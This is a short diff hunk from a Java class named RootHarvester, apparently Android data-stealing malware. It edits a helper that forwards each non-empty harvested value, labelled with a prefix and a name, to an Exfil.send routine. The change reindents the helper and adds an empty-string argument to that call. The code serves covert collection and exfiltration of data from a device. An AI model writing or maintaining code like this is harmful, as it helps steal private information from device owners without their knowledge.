@@ -59,9 +59,9 @@ public class RootHarvester {
     }
 
     private static void send(Context c, String p, String n, String v) {
-        if (v != null && !v.trim().isEmpty()) {
-            Exfil.send(c, "ARQ " + p + " :: " + n + " :: " + v);
-        }
+    if (v != null && !v.trim().isEmpty()) {
+        Exfil.send(c, "ARQ " + p + " :: " + n + " :: " + v, "");
+    }
     }
 
     private static String q(String s) {
